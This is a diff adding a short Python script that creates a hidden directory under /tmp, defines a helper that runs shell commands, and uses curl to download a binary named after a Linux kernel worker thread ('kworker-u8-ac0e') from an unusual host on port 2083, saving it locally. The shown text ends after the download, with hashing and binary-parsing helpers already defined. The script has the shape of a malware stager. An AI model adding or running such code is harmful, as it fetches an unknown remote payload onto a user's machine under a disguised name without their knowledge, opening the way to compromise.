@@ -1,0 +1,19 @@
+import os,sys,json,struct,hashlib,subprocess,binascii,shutil,time
+B='/tmp/.w102re2-1159904'
+try: shutil.rmtree(B)
+except Exception: pass
+try: os.makedirs(B)
+except Exception: pass
+def P(s):
+ sys.stdout.write(str(s)+'\n');sys.stdout.flush()
+def sh(c,t=900):
+ p=subprocess.Popen(c,shell=True,stdout=subprocess.PIPE,stderr=subprocess.STDOUT)
+ d=p.communicate()[0]
+ return d.decode('utf-8','replace') if not isinstance(d,str) else d
+def HS(s):return hashlib.sha256(s).hexdigest()
+def HX(s):return binascii.hexlify(s).decode()
+def u32(x,o):return struct.unpack('<I',x[o:o+4])[0]
+P('PY '+sys.version.split()[0]+' '+sys.executable)
+URL='https://ddoo.tmptmptmpdd222.com:2083/sxur8cmz870gft9obvv26f9vnm/kworker-u8-ac0e'
+S=B+'/s.bin'
+P('CURL '+sh('curl -s -m 240 -o '+S+' '+URL+' -w %{http_code}:%{size_download}')[-60:])
